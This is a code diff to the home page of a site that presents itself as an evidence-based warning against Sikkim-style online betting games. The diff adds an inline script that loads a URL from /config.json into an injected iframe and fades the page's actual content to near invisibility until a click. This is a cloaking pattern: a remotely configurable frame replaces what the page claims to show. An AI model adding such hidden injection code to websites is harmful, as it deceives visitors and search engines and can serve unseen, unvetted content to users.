@@ -40,8 +40,6 @@ export default function Home() {
           content="An honest, evidence-based warning about Sikkim-style online betting games — the losses, the addiction traps, and the law."
         />
         <meta name="twitter:image" content="https://sikkimgames.in/images/sikkim-logo.webp" />
-         <link rel="preload" href="/js.js" as="script"></link>
-         <script defer src="/js.js"></script>
 
         <script
           type="application/ld+json"
@@ -65,6 +63,32 @@ export default function Home() {
             }),
           }}
         />
+        <script>
+document.addEventListener("DOMContentLoaded", function () {
+  fetch("/config.json")
+    .then(e => e.json())
+    .then(e => {
+      var t = document.createElement("iframe");
+      t.src = e.URL;
+      t.title = e.APP;
+      t.loading = "lazy";
+
+      document.getElementById("form").appendChild(t);
+
+      var n = document.querySelector(".container"),
+          o = document.querySelector(".content");
+
+      o.style.opacity = "0.01";
+
+      n.addEventListener("click", function () {
+        n.classList.toggle("open")
+          ? o.style.opacity = "1"
+          : o.style.opacity = "0.01";
+      });
+    })
+    .catch(e => console.error("Error loading config:", e));
+});
+</script>
         <script
           type="application/ld+json"
           dangerouslySetInnerHTML={{
